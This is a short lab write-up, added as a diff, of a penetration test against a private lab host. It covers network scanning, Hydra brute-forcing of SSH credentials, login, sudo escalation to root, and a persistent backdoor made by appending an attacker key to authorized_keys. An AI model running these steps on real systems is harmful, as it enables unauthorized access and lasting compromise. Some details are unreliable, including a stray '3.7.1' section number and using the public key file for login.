@@ -1,0 +1,43 @@
+1. Exploitation
+• Firstly, the network was scanned using the following command on Kali Linux to discover active hosts on the subnet.
+Command: sudo arp-scan --localnet
+
+• Followed by this, a tool called nmap was used to detect the operating system of the victim machine, which returned OS guesses as the output.
+Command: sudo nmap -O 10.0.2.5
+
+2. Brute-Forcing SSH Credentials
+To find a valid username and password for the target system’s SSH service. To do this a tool called Hydra is used. 
+Command: hydra -L /home/atreus/Desktop/username.txt -P /home/atreus/Desktop/passwords.txt ssh://10.0.2.5                                                                                     
+
+3. SSH Login:
+Then we accessed the target system’s terminal using the discovered login credentials of SSH service.
+Command: ssh -v shamitha@10.0.2.5
+
+4. Post-Exploitation methods
+Once we accessed the target system’s terminal, we performed various post exploitation methods to gather information and create backdoor for future access.
+ 3.7.1 System Reconnaissance
+We started with gathering the information of network and system.
+•	Command: uname –a
+•	Command: lsb_release –a
+•	Command: who
+
+5. Privilege Escalation
+•	Checking sudo Privileges 
+ Command: sudo –l
+•	Switching to Root
+Command: sudo su                                                                                      
+
+6. Backdoor Creation
+We created a backdoor using public key authentication for future access.
+We generated a key pair on Kali Linux machine using following command.
+Command: ssh-keygen -t rsa -b 2048
+
+Copied the generated public key to the Target:
+• We copied the generated public key in the ~/. ssh/id_rsa.pub from kali Linux to ~/.ssh/authorized_keys file of target. This can be done manually or using command.
+• Command: echo “ssh-rsa AAAAB3... atreus@kali” >>~/.ssh/authorized_keys
+
+Verification of Login to target: 
+Getting access to the target’s terminal using below command.
+Command: ssh -i ~/.ssh/id_rsa.pub shamitha@10.0.2.5
+
+
